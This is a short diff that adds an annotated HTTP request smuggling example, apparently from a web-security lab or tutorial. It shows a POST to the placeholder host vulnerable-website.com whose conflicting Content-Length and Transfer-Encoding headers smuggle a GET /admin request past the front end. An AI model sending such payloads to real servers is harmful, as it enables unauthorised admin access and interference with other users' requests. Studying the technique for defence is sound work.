@@ -1,0 +1,12 @@
+{[!!!attacker!!!]POST /home HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 62[!!!hidden - overidden by TE!!!]
+Transfer-Encoding: chunked[!!!visible - override CL!!!]
+
+0
+
+}[!!!response 1 here!!!]{[!!!attacker!!!]GET /admin HTTP/1.1
+Host: vulnerable-website.com
+Foo: xGET /home HTTP/1.1
+Host: vulnerable-website.com}[!!!response 2 here!!!]{
